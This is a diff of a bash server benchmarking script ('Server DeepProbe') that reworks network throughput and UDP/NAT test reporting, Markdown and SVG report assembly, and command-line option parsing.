         # Multi-provider 10G-200G global pool (~45 multi-port servers across 22 hubs; shuffled per run to prevent congestion)
         local -a IPERF_POOL=(
@@ -15279,14 +20432,16 @@ run_module_network() {
         }
 
         local p_ent p_key p_cn p_en p_eps p_shuf
-        for p_ent in "${IPERF_POOL[@]}"; do
-            [[ -z "$p_ent" ]] && continue
-            IFS='|' read -r p_key p_cn p_en p_eps <<<"$p_ent"
-            p_shuf=$(shuffle_endpoints_spec "$p_eps")
-            ((do_sp4 == 1)) && _prerank_hub_family 4 "$p_key" "$p_cn" "$p_en" "$p_shuf" "$dir/ip4_rtt_${p_key}" &
-            ((do_sp6 == 1)) && _prerank_hub_family 6 "$p_key" "$p_cn" "$p_en" "$p_shuf" "$dir/ip6_rtt_${p_key}" &
-        done
-        wait
+        if [[ -z "$RAW_PROXY" ]]; then
+            for p_ent in "${IPERF_POOL[@]}"; do
+                [[ -z "$p_ent" ]] && continue
+                IFS='|' read -r p_key p_cn p_en p_eps <<<"$p_ent"
+                p_shuf=$(shuffle_endpoints_spec "$p_eps")
+                ((do_sp4 == 1)) && _prerank_hub_family 4 "$p_key" "$p_cn" "$p_en" "$p_shuf" "$dir/ip4_rtt_${p_key}" &
+                ((do_sp6 == 1)) && _prerank_hub_family 6 "$p_key" "$p_cn" "$p_en" "$p_shuf" "$dir/ip6_rtt_${p_key}" &
+            done
+            wait
+        fi
 
         local ranked4="$dir/iperf4_ranked.list" ranked6="$dir/iperf6_ranked.list"
         ((do_sp4 == 1)) && { LC_ALL=C sort -t'|' -k1,1n "$dir"/ip4_rtt_* >"$ranked4" 2>/dev/null || true; }
@@ -15308,20 +20463,33 @@ run_module_network() {
             done <"$ranked4"
         fi
         if ((do_sp4 == 1)) && [[ -z "$peak4_up" && -n "$st_bin" ]]; then
-            local pk_j
-            pk_j=$(HOME="$WORK_ROOT/home" timeout 28 "$st_bin" -t 8 --json --ua="$UA_CHROME" 2>/dev/null | grep -E '^\{.*"servers"' | tail -n 1 || true)
-            if [[ -n "$pk_j" ]]; then
-                IFS=$'\t' read -r peak4_lbl peak4_up peak4_dn peak4_ms < <(
-                    jq -r '.servers[0] | [
-                        (.name // "Nearest"),
-                        ((.ul_speed // 0) * 8.0 / 1000000.0),
-                        ((.dl_speed // 0) * 8.0 / 1000000.0),
-                        ((.latency // 0) / 1000000.0)
-                    ] | @tsv' <<<"$pk_j" 2>/dev/null
-                )
-                peak4_ms=$(fmt_ms_val "$peak4_ms")
-                [[ -z "$peak4_ms" ]] && peak4_ms="-"
-                peak4_retr="-"
+            local -a st_bind_args=()
+            local can_run_st=1
+            if [[ -n "$USE_NIC" ]]; then
+                local st_bst="" st_bip=""
+                IFS='|' read -r st_bst _ st_bip <<<"$(resolve_outbound_binding 4)"
+                if [[ "$st_bst" == "ok" && -n "$st_bip" ]] && "$st_bin" --help 2>&1 | grep -q -- '--interface'; then
+                    st_bind_args=(--interface="$st_bip")
+                else
+                    can_run_st=0
+                fi
+            fi
+            if ((can_run_st == 1)); then
+                local pk_j
+                pk_j=$(HOME="$WORK_ROOT/home" timeout 28 "$st_bin" "${st_bind_args[@]}" -t 8 --json --ua="$UA_CHROME" 2>/dev/null | grep -E '^\{.*"servers"' | tail -n 1 || true)
+                if [[ -n "$pk_j" ]]; then
+                    IFS=$'\t' read -r peak4_lbl peak4_up peak4_dn peak4_ms < <(
+                        jq -r '.servers[0] | [
+                            (.name // "Nearest"),
+                            ((.ul_speed // 0) * 8.0 / 1000000.0),
+                            ((.dl_speed // 0) * 8.0 / 1000000.0),
+                            ((.latency // 0) / 1000000.0)
+                        ] | @tsv' <<<"$pk_j" 2>/dev/null
+                    )
+                    peak4_ms=$(fmt_ms_val "$peak4_ms")
+                    [[ -z "$peak4_ms" ]] && peak4_ms="-"
+                    peak4_retr="-"
+                fi
             fi
         fi
 
@@ -15462,7 +20630,7 @@ run_module_network() {
     fi
     stop_spinner
 
-    read -r rx1 tx1 < <(read_netdev_rx_tx)
+    read -r rx1 tx1 < <(read_netdev_rx_tx "$bound_nic")
     local d_rx=$((rx1 > rx0 ? rx1 - rx0 : 0))
     local d_tx=$((tx1 > tx0 ? tx1 - tx0 : 0))
     local d_tot=$((d_rx + d_tx))
@@ -15626,7 +20794,7 @@ run_module_network() {
         fi
 
         # Section 3: NextTrace 9-Route China Return Analysis
-        if [[ $SKIP_TRACE -eq 0 && ( $HAS_V4 -eq 1 || $HAS_V6 -eq 1 ) ]]; then
+        if [[ $SKIP_TRACE -eq 0 && -z "$RAW_PROXY" && ( $HAS_V4 -eq 1 || $HAS_V6 -eq 1 ) ]]; then
             if ((cn)); then
                 print_section_header "三、三网回程路由 (NextTrace)"
             else
@@ -15647,6 +20815,7 @@ run_module_network() {
                 local b_bg="$Back_Blue"
                 [[ "$tr_tier" == "gia" ]] && b_bg="$Back_Green"
                 [[ "$tr_tier" == "mid" || "$tr_tier" == "gt" ]] && b_bg="$Back_Yellow"
+                [[ "$tr_tier" == "fail" ]] && b_bg="$Back_Red"
 
                 # Layout: Target(11) + Badge(11+1sp=12) + RTT(8) + Path(<=41) = 72 cols
                 local badge_pad
@@ -15728,7 +20897,7 @@ run_module_network() {
         fi
 
         # Section 5: UDP NAT Type, Core UDP Protocols & 200Mbps UDP Stream Quality
-        local nat_code q4_ok q6_ok d4_ok d6_ok s4_ok s6_ok q4_ms s4_ms q6_ms s6_ms stun_ms_disp="" quic_ms_disp=""
+        local nat_code q4_ok q6_ok d4_ok d6_ok s4_ok s6_ok sa4_ok sa6_ok q4_ms s4_ms q6_ms s6_ms stun_ms_disp="" quic_ms_disp=""
         nat_code=$(kv_get "$dir/udp_proto.kv" "nat_code")
         q4_ok=$(kv_get "$dir/udp_proto.kv" "quic_v4_ok")
         q6_ok=$(kv_get "$dir/udp_proto.kv" "quic_v6_ok")
@@ -15736,12 +20905,14 @@ run_module_network() {
         d6_ok=$(kv_get "$dir/udp_proto.kv" "dns_v6_ok")
         s4_ok=$(kv_get "$dir/udp_proto.kv" "stun_v4_ok")
         s6_ok=$(kv_get "$dir/udp_proto.kv" "stun_v6_ok")
+        sa4_ok=$(kv_get "$dir/udp_proto.kv" "stun_any_v4_ok")
+        sa6_ok=$(kv_get "$dir/udp_proto.kv" "stun_any_v6_ok")
         q4_ms=$(kv_get "$dir/udp_proto.kv" "quic_v4_ms")
         s4_ms=$(kv_get "$dir/udp_proto.kv" "stun_v4_ms")
         q6_ms=$(kv_get "$dir/udp_proto.kv" "quic_v6_ms")
         s6_ms=$(kv_get "$dir/udp_proto.kv" "stun_v6_ms")
-        [[ "$s4_ok" == "1" ]] && stun_ms_disp="$s4_ms"
-        [[ -z "$stun_ms_disp" && "$s6_ok" == "1" ]] && stun_ms_disp="$s6_ms"
+        [[ "$s4_ok" == "1" || "$sa4_ok" == "1" ]] && stun_ms_disp="$s4_ms"
+        [[ -z "$stun_ms_disp" && ( "$s6_ok" == "1" || "$sa6_ok" == "1" ) ]] && stun_ms_disp="$s6_ms"
         [[ "$q4_ok" == "1" ]] && quic_ms_disp="$q4_ms"
         [[ -z "$quic_ms_disp" && "$q6_ok" == "1" ]] && quic_ms_disp="$q6_ms"
 
@@ -15777,9 +20948,18 @@ run_module_network() {
                 nat4)
                     nat_bg="$Back_Red"
                     ((cn)) && nat_lbl="NAT4 对称型" || nat_lbl="Symmetric NAT4" ;;
-                stun_ok|nat_detected)
+                stun_ok)
                     nat_bg="$Back_Cyan"
-                    ((cn)) && nat_lbl="STUN 连通" || nat_lbl="STUN Reachable" ;;
+                    ((cn)) && nat_lbl="STUN 连通 (过滤未知)" || nat_lbl="STUN OK (Filter Unk)" ;;
+                nat_detected)
+                    nat_bg="$Back_Cyan"
+                    ((cn)) && nat_lbl="IPv6 NAT 连通" || nat_lbl="IPv6 NAT Reachable" ;;
+                stun_unreach)
+                    nat_bg="$Back_Yellow"
+                    ((cn)) && nat_lbl="STUN 受限 (UDP正常)" || nat_lbl="STUN Filtered (UDP OK)" ;;
+                untested)
+                    nat_bg="$Back_Yellow"
+                    ((cn)) && nat_lbl="未检测 (缺Python)" || nat_lbl="Untested (No Py3)" ;;
                 *)
                     nat_bg="$Back_Red"
                     ((cn)) && nat_lbl="UDP 阻断" || nat_lbl="UDP Blocked" ;;
@@ -15799,25 +20979,33 @@ run_module_network() {
                 [[ $HAS_V4 -eq 1 && $CHECK_V4 -eq 1 ]] && need4=1
                 [[ $HAS_V6 -eq 1 && $CHECK_V6 -eq 1 ]] && need6=1
                 local bg="$Back_Green" tag=""
-                if ((need4 == 1 && need6 == 1)); then
+                if [[ "$nat_code" == "untested" ]]; then
+                    bg="$Back_Yellow"; ((cn)) && tag="未测" || tag="N/A"
+                elif ((need4 == 1 && need6 == 1)); then
                     if [[ "$ok4" == "1" && "$ok6" == "1" ]]; then
                         bg="$Back_Green"; tag="v4/v6"
                     elif [[ "$ok4" == "1" ]]; then
                         bg="$Back_Yellow"; tag="v4"
                     elif [[ "$ok6" == "1" ]]; then
                         bg="$Back_Yellow"; tag="v6"
+                    elif [[ -z "$ok4" && -z "$ok6" ]]; then
+                        bg="$Back_Yellow"; ((cn)) && tag="未测" || tag="N/A"
                     else
                         bg="$Back_Red"; ((cn)) && tag="阻断" || tag="Fail"
                     fi
                 elif ((need4 == 1)); then
                     if [[ "$ok4" == "1" ]]; then
                         bg="$Back_Green"; tag="v4"
+                    elif [[ -z "$ok4" ]]; then
+                        bg="$Back_Yellow"; ((cn)) && tag="未测" || tag="N/A"
                     else
                         bg="$Back_Red"; ((cn)) && tag="阻断" || tag="Fail"
                     fi
                 else
                     if [[ "$ok6" == "1" ]]; then
                         bg="$Back_Green"; tag="v6"
+                    elif [[ -z "$ok6" ]]; then
+                        bg="$Back_Yellow"; ((cn)) && tag="未测" || tag="N/A"
                     else
                         bg="$Back_Red"; ((cn)) && tag="阻断" || tag="Fail"
                     fi
@@ -15830,9 +21018,9 @@ run_module_network() {
             else
                 printf "${Font_Cyan}UDP Protocols:      ${Font_Suffix}"
             fi
-            _udp_proto_pill "QUIC/443" "${q4_ok:-0}" "${q6_ok:-0}"
-            _udp_proto_pill "STUN/3478" "${s4_ok:-0}" "${s6_ok:-0}"
-            _udp_proto_pill "DNS/53" "${d4_ok:-0}" "${d6_ok:-0}"
+            _udp_proto_pill "QUIC/443" "$q4_ok" "$q6_ok"
+            _udp_proto_pill "STUN/3478" "$s4_ok" "$s6_ok"
+            _udp_proto_pill "DNS/53" "$d4_ok" "$d6_ok"
             printf "\n"
 
             # 200Mbps Quantitative UDP Stream Table (23 + 12 + 12 + 12 + 13 = 72 cols)
@@ -15861,22 +21049,22 @@ run_module_network() {
                     [[ "$uok_rx" == "1" ]] && rx_d="$(fmt_mbps "$urx")" || rx_d="-"
                     jit_d="${ujit}ms"
                     j_col="$Font_Green"
-                    awk -v j="${ujit:-0}" 'BEGIN { exit !(j+0 >= 5.0 && j+0 < 20.0) }' && j_col="$Font_Yellow"
-                    awk -v j="${ujit:-0}" 'BEGIN { exit !(j+0 >= 20.0) }' && j_col="$Font_Red"
+                    LC_ALL=C awk -v j="${ujit:-0}" 'BEGIN { exit !(j+0 >= 5.0 && j+0 < 20.0) }' && j_col="$Font_Yellow"
+                    LC_ALL=C awk -v j="${ujit:-0}" 'BEGIN { exit !(j+0 >= 20.0) }' && j_col="$Font_Red"
 
                     if [[ "$uok_tx" == "1" && "$uok_rx" == "1" ]]; then
-                        loss_d=$(awk -v a="${ul_tx:-0}" -v b="${ul_rx:-0}" 'BEGIN {
+                        loss_d=$(LC_ALL=C awk -v a="${ul_tx:-0}" -v b="${ul_rx:-0}" 'BEGIN {
                             if (a+0 < 0.05 && b+0 < 0.05) printf "0.0%%"
                             else printf "%.1f%%/%.1f%%", a+0, b+0
                         }')
                     elif [[ "$uok_tx" == "1" ]]; then
-                        loss_d=$(awk -v a="${ul_tx:-0}" 'BEGIN { printf "%.1f%%", a+0 }')
+                        loss_d=$(LC_ALL=C awk -v a="${ul_tx:-0}" 'BEGIN { printf "%.1f%%", a+0 }')
                     else
-                        loss_d=$(awk -v b="${ul_rx:-0}" 'BEGIN { printf "%.1f%%", b+0 }')
+                        loss_d=$(LC_ALL=C awk -v b="${ul_rx:-0}" 'BEGIN { printf "%.1f%%", b+0 }')
                     fi
                     l_col="$Font_Green"
-                    awk -v a="${ul_tx:-0}" -v b="${ul_rx:-0}" 'BEGIN { m=(a+0 > b+0 ? a+0 : b+0); exit !(m >= 1.0 && m < 10.0) }' && l_col="$Font_Yellow"
-                    awk -v a="${ul_tx:-0}" -v b="${ul_rx:-0}" 'BEGIN { m=(a+0 > b+0 ? a+0 : b+0); exit !(m >= 10.0) }' && l_col="$Font_Red"
+                    LC_ALL=C awk -v a="${ul_tx:-0}" -v b="${ul_rx:-0}" 'BEGIN { m=(a+0 > b+0 ? a+0 : b+0); exit !(m >= 1.0 && m < 10.0) }' && l_col="$Font_Yellow"
+                    LC_ALL=C awk -v a="${ul_tx:-0}" -v b="${ul_rx:-0}" 'BEGIN { m=(a+0 > b+0 ? a+0 : b+0); exit !(m >= 10.0) }' && l_col="$Font_Red"
 
                     printf "${Font_Cyan}%s${Font_Green}%s%s${j_col}%s${Font_Suffix}${l_col}%s${Font_Suffix}\n" \
                         "$(pad_cols_right "$u_lbl" 23)" \
@@ -15925,9 +21113,7 @@ run_module_network() {
     fi
 
     if [[ $MODE_OUTPUT -eq 1 && "$OUTPUT_FILE" =~ \.[sS][vV][gG]$ ]]; then
-        local svg_ext="${OUTPUT_FILE##*.}"
-        local svg_base="${OUTPUT_FILE%.*}"
-        render_report_svg "Server DeepProbe · Network & Throughput" "${svg_base}_net.${svg_ext}" <<<"$report_body"
+        render_report_svg "Server DeepProbe · Network & Throughput" "$(svg_output_target_path net)" 1 <<<"$report_body" || exit $?
     fi
 
     # ---------------- Build Structured NET_JSON ----------------
@@ -15973,7 +21159,7 @@ run_module_network() {
 
     local sp_global_json="[]"
     if [[ -s "$dir/st_global.list" ]]; then
-        sp_global_json=$(awk -F'|' '
+        sp_global_json=$(LC_ALL=C awk -F'|' '
         function jesc(s, r){r=s;gsub(/\\/,"\\\\",r);gsub(/"/,"\\\"",r);return r}
         BEGIN{printf "["}
         NF>=5{if(n++>0)printf ","; printf "{\"location\":\"%s\",\"mode\":\"1T\",\"sendMbps\":%.1f,\"recvMbps\":%.1f,\"latencyMs\":\"%s\",\"retransmits\":\"%s\"}", jesc($1), $2+0, $3+0, jesc($4), jesc($5)}
@@ -15982,13 +21168,13 @@ run_module_network() {
 
     local udp_stream_json="[]"
     if [[ -s "$dir/udp_stream.list" ]]; then
-        udp_stream_json=$(awk -F'|' '
+        udp_stream_json=$(LC_ALL=C awk -F'|' '
         function jesc(s, r){r=s;gsub(/\\/,"\\\\",r);gsub(/"/,"\\\"",r);return r}
         BEGIN{printf "["}
         NF>=8{
             if(n++>0) printf ","
-            printf "{\"location\":\"%s\",\"targetMbps\":200,\"sendMbps\":%s,\"recvMbps\":%s,\"jitterMs\":%.2f,\"sendLossPct\":%.2f,\"recvLossPct\":%.2f}", \
-                jesc($1), ($7=="1" ? sprintf("%.1f",$2+0) : "null"), ($8=="1" ? sprintf("%.1f",$3+0) : "null"), $4+0, $5+0, $6+0
+            printf "{\"location\":\"%s\",\"targetMbps\":200,\"sendMbps\":%s,\"recvMbps\":%s,\"jitterMs\":%.2f,\"sendLossPct\":%s,\"recvLossPct\":%s}", \
+                jesc($1), ($7=="1" ? sprintf("%.1f",$2+0) : "null"), ($8=="1" ? sprintf("%.1f",$3+0) : "null"), $4+0, ($7=="1" ? sprintf("%.2f",$5+0) : "null"), ($8=="1" ? sprintf("%.2f",$6+0) : "null")
         }
         END{printf "]"}' "$dir/udp_stream.list")
     fi
@@ -16033,9 +21219,9 @@ run_module_network() {
             },
             udp: {
                 natType: (if $nat=="" then null else $nat end),
-                quic443: { ipv4: ($q4=="1"), ipv6: ($q6=="1") },
-                stun3478: { ipv4: ($s4=="1"), ipv6: ($s6=="1") },
-                dns53: { ipv4: ($d4=="1"), ipv6: ($d6=="1") },
+                quic443: { ipv4: (if $q4=="" then null else ($q4=="1") end), ipv6: (if $q6=="" then null else ($q6=="1") end) },
+                stun3478: { ipv4: (if $s4=="" then null else ($s4=="1") end), ipv6: (if $s6=="" then null else ($s6=="1") end) },
+                dns53: { ipv4: (if $d4=="" then null else ($d4=="1") end), ipv6: (if $d6=="" then null else ($d6=="1") end) },
                 stream200Mbps: $udp_streams
             }
         }')
@@ -16079,31 +21265,52 @@ assemble_unified_markdown() {
     local cn=1
     [[ "$LANG_CODE" == "en" ]] && cn=0
 
-    # Horizontal tabs format (:::: tabs / ::: tab-item) with plain ![](https://...) images
-    local -a tab_items=()
-    if ((cn)); then
-        [[ -n "$HW_IMG_URL" ]]  && tab_items+=("硬件基准|$HW_IMG_URL")
-        [[ -n "$IP4_IMG_URL" ]] && tab_items+=("IPv4 质量|$IP4_IMG_URL")
-        [[ -n "$IP6_IMG_URL" ]] && tab_items+=("IPv6 质量|$IP6_IMG_URL")
-        [[ -n "$NET_IMG_URL" ]] && tab_items+=("网络测速|$NET_IMG_URL")
-    else
-        [[ -n "$HW_IMG_URL" ]]  && tab_items+=("Hardware|$HW_IMG_URL")
-        [[ -n "$IP4_IMG_URL" ]] && tab_items+=("IPv4|$IP4_IMG_URL")
-        [[ -n "$IP6_IMG_URL" ]] && tab_items+=("IPv6|$IP6_IMG_URL")
-        [[ -n "$NET_IMG_URL" ]] && tab_items+=("Network|$NET_IMG_URL")
-    fi
+    # Horizontal tabs format (:::: tabs / ::: tab-item) with plain ![](https://...) images.
+    # If at least one module image uploaded while another module's image upload timed out, preserve that module's
+    # structured Markdown fallback inside its tab rather than dropping the module from the report!
+    local any_img=0
+    [[ -n "$HW_IMG_URL" || -n "$IP4_IMG_URL" || -n "$IP6_IMG_URL" || -n "$NET_IMG_URL" ]] && any_img=1
 
-    if ((${#tab_items[@]} > 0)); then
+    if ((any_img)); then
+        local -a tab_titles=() tab_bodies=()
+        local lbl_hw="Hardware" lbl_v4="IPv4" lbl_v6="IPv6" lbl_net="Network"
+        if ((cn)); then
+            lbl_hw="硬件基准"; lbl_v4="IPv4 质量"; lbl_v6="IPv6 质量"; lbl_net="网络测速"
+        fi
+        if [[ -n "$HW_IMG_URL" ]]; then
+            tab_titles+=("$lbl_hw"); tab_bodies+=("![]($HW_IMG_URL)")
+        elif [[ -n "$HW_MD_SECTION" ]]; then
+            tab_titles+=("$lbl_hw"); tab_bodies+=("$HW_MD_SECTION")
+        fi
+
+        local ip_md_idx=0
+        if [[ -n "$IP4_IMG_URL" ]]; then
+            tab_titles+=("$lbl_v4"); tab_bodies+=("![]($IP4_IMG_URL)")
+            [[ $HAS_V4 -eq 1 && $CHECK_V4 -eq 1 ]] && ((ip_md_idx++))
+        elif [[ $RUN_MOD_IP -eq 1 && $HAS_V4 -eq 1 && $CHECK_V4 -eq 1 && -n "${IP_MD_SECTIONS[$ip_md_idx]:-}" ]]; then
+            tab_titles+=("$lbl_v4"); tab_bodies+=("${IP_MD_SECTIONS[$ip_md_idx]}")
+            ((ip_md_idx++))
+        fi
+
+        if [[ -n "$IP6_IMG_URL" ]]; then
+            tab_titles+=("$lbl_v6"); tab_bodies+=("![]($IP6_IMG_URL)")
+        elif [[ $RUN_MOD_IP -eq 1 && $HAS_V6 -eq 1 && $CHECK_V6 -eq 1 && -n "${IP_MD_SECTIONS[$ip_md_idx]:-}" ]]; then
+            tab_titles+=("$lbl_v6"); tab_bodies+=("${IP_MD_SECTIONS[$ip_md_idx]}")
+        fi
+
+        if [[ -n "$NET_IMG_URL" ]]; then
+            tab_titles+=("$lbl_net"); tab_bodies+=("![]($NET_IMG_URL)")
+        elif [[ -n "$NET_MD_SECTION" ]]; then
+            tab_titles+=("$lbl_net"); tab_bodies+=("$NET_MD_SECTION")
+        fi
+
         {
             printf ":::: tabs\n"
-            local idx=0 item t_lbl t_url
-            for item in "${tab_items[@]}"; do
-                ((++idx))
-                t_lbl="${item%%|*}"
-                t_url="${item#*|}"
-                ((idx > 1)) && printf "\n"
-                printf "::: tab-item %s\n" "$t_lbl"
-                printf "![](%s)\n" "$t_url"
+            local idx
+            for idx in "${!tab_titles[@]}"; do
+                ((idx > 0)) && printf "\n"
+                printf "::: tab-item %s\n" "${tab_titles[$idx]}"
+                printf "%s\n" "${tab_bodies[$idx]}"
                 printf ":::\n"
             done
             printf "::::\n"
@@ -16111,7 +21318,7 @@ assemble_unified_markdown() {
         return 0
     fi
 
-    # Fallback ONLY when -I (--no-img) disabled image generation
+    # Fallback when -I (--no-img) disabled image generation or all image hosts were unreachable
     {
         [[ -n "$HW_MD_SECTION" ]] && printf "%s\n" "$HW_MD_SECTION"
         if ((${#IP_MD_SECTIONS[@]} > 0)); then
@@ -16238,6 +21445,44 @@ print_share_summary_box() {
     fi
     print_sub_divider 0
 
+    _fit_share_path() {
+        local p="$1" max_w="$2"
+        if (($(display_width "$p") <= max_w)); then
+            printf '%s' "$p"
+            return
+        fi
+        local base="${p##*/}"
+        local sfx=".../${base}"
+        local sfx_w
+        sfx_w=$(display_width "$sfx")
+        if ((sfx_w <= max_w)); then
+            local rem=$((max_w - sfx_w))
+            local dir_p="${p%/*}"
+            local kept="" i ch cand
+            for ((i = 0; i < ${#dir_p}; i++)); do
+                ch="${dir_p:i:1}"
+                cand="${kept}${ch}"
+                if (($(display_width "$cand") > rem)); then
+                    break
+                fi
+                kept="$cand"
+            done
+            printf '%s%s' "$kept" "$sfx"
+        else
+            local rem=$((max_w - 3))
+            local tail_kept="" i ch cand
+            for ((i = ${#p} - 1; i >= 0; i--)); do
+                ch="${p:i:1}"
+                cand="${ch}${tail_kept}"
+                if (($(display_width "$cand") > rem)); then
+                    break
+                fi
+                tail_kept="$cand"
+            done
+            printf '...%s' "$tail_kept"
+        fi
+    }
+
     if ((cn)); then
         [[ -n "$HW_IMG_URL" ]]  && printf "${Font_Cyan}硬件基准图片：  ${Font_Green}%s${Font_Suffix}\n" "$HW_IMG_URL"
         [[ -n "$IP4_IMG_URL" ]] && printf "${Font_Cyan}IPv4质量图片：  ${Font_Green}%s${Font_Suffix}\n" "$IP4_IMG_URL"
@@ -16250,10 +21495,12 @@ print_share_summary_box() {
         [[ -n "$GIST_URL" ]] && printf "${Font_Cyan}GitHub Gist：   ${Font_Green}%s${Font_Suffix}\n" "$GIST_URL"
         printf "${Font_Cyan}测试耗时：      ${Font_Green}%s${Font_Suffix}\n" "$elapsed_str"
         if [[ -n "$APPENDED_LOG_PATH" ]]; then
-            printf "${Font_Cyan}本地测试记录：  ${Font_Green}%s${Font_Suffix}\n" "$APPENDED_LOG_PATH"
+            printf "${Font_Cyan}本地测试记录：  ${Font_Green}%s${Font_Suffix}\n" "$(_fit_share_path "$APPENDED_LOG_PATH" 56)"
         fi
         if [[ $MODE_OUTPUT -eq 1 ]]; then
-            printf "${Font_Cyan}本地输出文件：  ${Font_Green}%s${Font_Suffix}\n" "$OUTPUT_FILE"
+            local disp_out="$OUTPUT_FILE"
+            [[ "$OUTPUT_FILE" =~ \.[sS][vV][gG]$ ]] && disp_out="${OUTPUT_FILE%.[sS][vV][gG]}_*.svg"
+            printf "${Font_Cyan}本地输出文件：  ${Font_Green}%s${Font_Suffix}\n" "$(_fit_share_path "$disp_out" 56)"
         fi
     else
         [[ -n "$HW_IMG_URL" ]]  && printf "${Font_Cyan}Hardware Image:     ${Font_Green}%s${Font_Suffix}\n" "$HW_IMG_URL"
@@ -16267,10 +21514,12 @@ print_share_summary_box() {
         [[ -n "$GIST_URL" ]] && printf "${Font_Cyan}GitHub Gist:        ${Font_Green}%s${Font_Suffix}\n" "$GIST_URL"
         printf "${Font_Cyan}Elapsed Time:       ${Font_Green}%s${Font_Suffix}\n" "$elapsed_str"
         if [[ -n "$APPENDED_LOG_PATH" ]]; then
-            printf "${Font_Cyan}History File:       ${Font_Green}%s${Font_Suffix}\n" "$APPENDED_LOG_PATH"
+            printf "${Font_Cyan}History File:       ${Font_Green}%s${Font_Suffix}\n" "$(_fit_share_path "$APPENDED_LOG_PATH" 52)"
         fi
         if [[ $MODE_OUTPUT -eq 1 ]]; then
-            printf "${Font_Cyan}Output File:        ${Font_Green}%s${Font_Suffix}\n" "$OUTPUT_FILE"
+            local disp_out="$OUTPUT_FILE"
+            [[ "$OUTPUT_FILE" =~ \.[sS][vV][gG]$ ]] && disp_out="${OUTPUT_FILE%.[sS][vV][gG]}_*.svg"
+            printf "${Font_Cyan}Output File:        ${Font_Green}%s${Font_Suffix}\n" "$(_fit_share_path "$disp_out" 52)"
         fi
     fi
     printf '%72s\n' '' | tr ' ' '='
@@ -16303,9 +21552,19 @@ parse_module_selector() {
 }
 
 parse_args() {
-    local -a args=()
-    local arg
-    for arg in "$@"; do
+    local -a argv=("$@")
+    local idx=0 argc=${#argv[@]}
+    _require_opt_val() {
+        local val="${1:-}"
+        if [[ -z "$val" || "$val" == -* ]]; then
+            init_lang
+            echo -e "${Font_Red}${Font_B}${L[err_param]}${Font_Suffix}" >&2
+            exit 1
+        fi
+    }
+    while ((idx < argc)); do
+        local arg="${argv[$idx]}"
+        ((idx++))
         case "$arg" in
             --no-img|--no-image) UPLOAD_IMG=0 ;;
             --no-paste)          UPLOAD_PASTE=0 ;;
@@ -16313,6 +21572,7 @@ parse_args() {
             --keep-deps)         KEEP_INSTALLED_DEPS=1 ;;
             --gist)              UPLOAD_GIST=1 ;;
             --no-swap)           ENABLE_TEMP_SWAP=0 ;;
+            --skip-cpu|--no-cpu) SKIP_CPUBENCH=1 ;;
             --skip-gb|--no-gb)   SKIP_GB5=1 ;;
             --skip-fio|--no-fio) SKIP_FIO=1 ;;
             --skip-mem|--no-mem) SKIP_MEMBENCH=1 ;;
@@ -16320,41 +21580,62 @@ parse_args() {
             --skip-trace)        SKIP_TRACE=1 ;;
             --version)           show_versions ;;
             --help)              show_help ;;
-            *)                   args+=("$arg") ;;
-        esac
-    done
-    OPTIND=1
-    while getopts ":46fhi:jl:no:x:yEGIM:PR:SV" opt "${args[@]}"; do
-        case "$opt" in
-            4)
-                if [[ $CHECK_V4 -eq 0 ]]; then init_lang; echo -e "${Font_Red}${L[err_param]}${Font_Suffix}" >&2; exit 4; fi
-                CHECK_V6=0 ;;
-            6)
-                if [[ $CHECK_V6 -eq 0 ]]; then init_lang; echo -e "${Font_Red}${L[err_param]}${Font_Suffix}" >&2; exit 6; fi
-                CHECK_V4=0 ;;
-            f) FULL_IP=1 ;;
-            h) show_help ;;
-            i) USE_NIC="$OPTARG" ;;
-            j) MODE_JSON=1 ;;
-            l)
-                case "${OPTARG,,}" in
-                    cn|zh*) LANG_CODE="cn" ;;
-                    *)      LANG_CODE="en" ;;
-                esac ;;
-            n) MODE_NO_DEP=1 ;;
-            o)
-                MODE_OUTPUT=1
-                OUTPUT_FILE="$OPTARG" ;;
-            x) setup_proxy "$OPTARG" ;;
-            y) MODE_YES_DEP=1 ;;
-            E) LANG_CODE="en" ;;
-            G) SKIP_GB5=1 ;;
-            I) UPLOAD_IMG=0 ;;
-            M) parse_module_selector "$OPTARG" ;;
-            P) UPLOAD_PASTE=0 ;;
-            R) REGION_OPT="$OPTARG" ;;
-            S) SKIP_MAIL=1 ;;
-            V) show_versions ;;
+            --*|-|"")
+                init_lang
+                echo -e "${Font_Red}${Font_B}${L[err_param]}${Font_Suffix}" >&2
+                exit 1 ;;
+            -*)
+                local s="${arg#-}" pos=0 slen=${#arg}
+                ((slen--))
+                while ((pos < slen)); do
+                    local ch="${s:$pos:1}"
+                    ((pos++))
+                    case "$ch" in
+                        4)
+                            if [[ $CHECK_V4 -eq 0 ]]; then init_lang; echo -e "${Font_Red}${L[err_param]}${Font_Suffix}" >&2; exit 4; fi
+                            CHECK_V6=0 ;;
+                        6)
+                            if [[ $CHECK_V6 -eq 0 ]]; then init_lang; echo -e "${Font_Red}${L[err_param]}${Font_Suffix}" >&2; exit 6; fi
+                            CHECK_V4=0 ;;
+                        f) FULL_IP=1 ;;
+                        h) show_help ;;
+                        j) MODE_JSON=1 ;;
+                        n) MODE_NO_DEP=1 ;;
+                        y) MODE_YES_DEP=1 ;;
+                        E) LANG_CODE="en" ;;
+                        G) SKIP_GB5=1 ;;
+                        I) UPLOAD_IMG=0 ;;
+                        P) UPLOAD_PASTE=0 ;;
+                        S) SKIP_MAIL=1 ;;
+                        V) show_versions ;;
+                        i|l|o|x|M|R)
+                            local opt_val=""
+                            if ((pos < slen)); then
+                                opt_val="${s:$pos}"
+                                pos=$slen
+                            elif ((idx < argc)); then
+                                opt_val="${argv[$idx]}"
+                                ((idx++))
+                            fi
+                            _require_opt_val "$opt_val"
+                            case "$ch" in
+                                i) USE_NIC="$opt_val" ;;
+                                l)
+                                    case "${opt_val,,}" in
+                                        cn|zh*) LANG_CODE="cn" ;;
+                                        *)      LANG_CODE="en" ;;
+                                    esac ;;
+                                o) MODE_OUTPUT=1; OUTPUT_FILE="$opt_val" ;;
+                                x) setup_proxy "$opt_val" ;;
+                                M) parse_module_selector "$opt_val" ;;
+                                R) REGION_OPT="$opt_val" ;;
+                            esac ;;
+                        *)
+                            init_lang
+                            echo -e "${Font_Red}${Font_B}${L[err_param]}${Font_Suffix}" >&2
+                            exit 1 ;;
+                    esac
+                done ;;
             *)
                 init_lang
                 echo -e "${Font_Red}${Font_B}${L[err_param]}${Font_Suffix}" >&2
@@ -16369,18 +21650,32 @@ main() {
     init_lang
 
     if [[ $MODE_OUTPUT -eq 1 ]]; then
-        if [[ -e "$OUTPUT_FILE" ]]; then
-            echo -e "${Font_Red}${Font_B}${L[err_out_exists]}${Font_Suffix}" >&2
-            exit 10
-        fi
